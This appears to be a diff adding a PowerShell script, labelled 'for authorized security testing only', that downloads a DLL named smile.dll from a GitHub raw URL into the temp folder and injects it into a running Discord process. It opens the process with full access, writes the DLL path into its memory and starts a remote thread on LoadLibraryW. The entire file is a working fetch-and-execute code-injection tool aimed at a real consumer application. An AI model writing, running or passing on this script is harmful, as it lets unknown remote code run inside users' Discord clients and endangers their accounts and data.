@@ -1,0 +1,123 @@
+# ============================================================
+# DLL Download & Inject into discord.exe
+# For authorized security testing only
+# ============================================================
+
+$ErrorActionPreference = "Stop"
+
+# --- Config ---
+$DllUrl   = "https://raw.githubusercontent.com/nulltech592/smile.dll/main/smile.dll"
+$DllPath  = "$env:TEMP\smile.dll"
+$ProcName = "discord"
+
+# --- Step 1: Download the DLL ---
+Write-Host "[*] Downloading DLL..." -ForegroundColor Cyan
+Invoke-WebRequest -Uri $DllUrl -OutFile $DllPath -UseBasicParsing
+
+if (-not (Test-Path $DllPath)) {
+    Write-Host "[!] Download failed." -ForegroundColor Red
+    exit 1
+}
+Write-Host "[+] DLL saved to: $DllPath" -ForegroundColor Green
+
+# --- Step 2: Find the target process ---
+$proc = Get-Process -Name $ProcName -ErrorAction SilentlyContinue | Select-Object -First 1
+if (-not $proc) {
+    Write-Host "[!] $ProcName.exe not running. Attempting to start it..." -ForegroundColor Yellow
+    $discordExe = "$env:LOCALAPPDATA\Discord\Update.exe"
+    if (Test-Path $discordExe) {
+        Start-Process $discordExe -ArgumentList "--processStart Discord.exe"
+        Start-Sleep -Seconds 10
+        $proc = Get-Process -Name $ProcName -ErrorAction SilentlyContinue | Select-Object -First 1
+    }
+    if (-not $proc) {
+        Write-Host "[!] Could not find or start $ProcName.exe" -ForegroundColor Red
+        exit 1
+    }
+}
+$targetPid = $proc.Id
+Write-Host "[+] Found $ProcName.exe (PID: $targetPid)" -ForegroundColor Green
+
+# --- Step 3: Win32 API definitions ---
+Add-Type -TypeDefinition @"
+using System;
+using System.Runtime.InteropServices;
+
+public class Injector
+{
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern IntPtr OpenProcess(uint dwDesiredAccess, bool bInheritHandle, int dwProcessId);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern IntPtr VirtualAllocEx(IntPtr hProcess, IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern bool WriteProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, uint nSize, out IntPtr lpNumberOfBytesWritten);
+
+    [DllImport("kernel32.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+    public static extern IntPtr GetProcAddress(IntPtr hModule, string procName);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern IntPtr GetModuleHandleW(string lpModuleName);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern IntPtr CreateRemoteThread(IntPtr hProcess, IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress, IntPtr lpParameter, uint dwCreationFlags, out IntPtr lpThreadId);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern uint WaitForSingleObject(IntPtr hHandle, uint dwMilliseconds);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern bool CloseHandle(IntPtr hObject);
+}
+"@
+
+# --- Step 4: Inject ---
+# Access rights: PROCESS_CREATE_THREAD | PROCESS_QUERY_INFORMATION |
+#                PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_VM_READ
+$ACCESS = 0x001F0FFF  # PROCESS_ALL_ACCESS (simpler, works for same-user procs)
+$hProcess = [Injector]::OpenProcess($ACCESS, $false, $targetPid)
+if ($hProcess -eq [IntPtr]::Zero) {
+    Write-Host "[!] OpenProcess failed. Error: $([Runtime.InteropServices.Marshal]::GetLastWin32Error())" -ForegroundColor Red
+    exit 1
+}
+Write-Host "[+] Process handle opened" -ForegroundColor Green
+
+# Resolve LoadLibraryW address in our own process (works because kernel32 is
+# loaded at the same base address in both processes under ASLR per-boot)
+$hKernel32 = [Injector]::GetModuleHandleW("kernel32.dll")
+$loadLibAddr = [Injector]::GetProcAddress($hKernel32, "LoadLibraryW")
+Write-Host "[+] LoadLibraryW @ 0x$($loadLibAddr.ToString('X'))" -ForegroundColor Green
+
+# Allocate memory in target for the DLL path
+$dllPathBytes = [System.Text.Encoding]::Unicode.GetBytes($DllPath + [char]0)
+$allocSize = [uint32]($dllPathBytes.Length)
+$remoteMem = [Injector]::VirtualAllocEx($hProcess, [IntPtr]::Zero, $allocSize, 0x3000, 0x04) # MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE
+if ($remoteMem -eq [IntPtr]::Zero) {
+    Write-Host "[!] VirtualAllocEx failed. Error: $([Runtime.InteropServices.Marshal]::GetLastWin32Error())" -ForegroundColor Red
+    exit 1
+}
+Write-Host "[+] Remote memory allocated @ 0x$($remoteMem.ToString('X'))" -ForegroundColor Green
+
+# Write DLL path into target memory
+$written = [IntPtr]::Zero
+$ok = [Injector]::WriteProcessMemory($hProcess, $remoteMem, $dllPathBytes, $allocSize, [ref]$written)
+if (-not $ok) {
+    Write-Host "[!] WriteProcessMemory failed. Error: $([Runtime.InteropServices.Marshal]::GetLastWin32Error())" -ForegroundColor Red
+    exit 1
+}
+Write-Host "[+] DLL path written ($($written.ToInt32()) bytes)" -ForegroundColor Green
+
+# Execute LoadLibraryW(dllPath) in the target process
+$threadId = [IntPtr]::Zero
+$hThread = [Injector]::CreateRemoteThread($hProcess, [IntPtr]::Zero, 0, $loadLibAddr, $remoteMem, 0, [ref]$threadId)
+if ($hThread -eq [IntPtr]::Zero) {
+    Write-Host "[!] CreateRemoteThread failed. Error: $([Runtime.InteropServices.Marshal]::GetLastWin32Error())" -ForegroundColor Red
+    exit 1
+}
+Write-Host "[+] Remote thread created (TID: $($threadId))" -ForegroundColor Green
+
+[Injector]::WaitForSingleObject($hThread, 5000) | Out-Null
+[Injector]::CloseHandle($hThread) | Out-Null
+[Injector]::CloseHandle($hProcess) | Out-Null
+
+Write-Host "[+] Injection complete. Verify with: (Get-Process discord).Modules | Where-Object { `$_.FileName -like '*smile*' }" -ForegroundColor Green
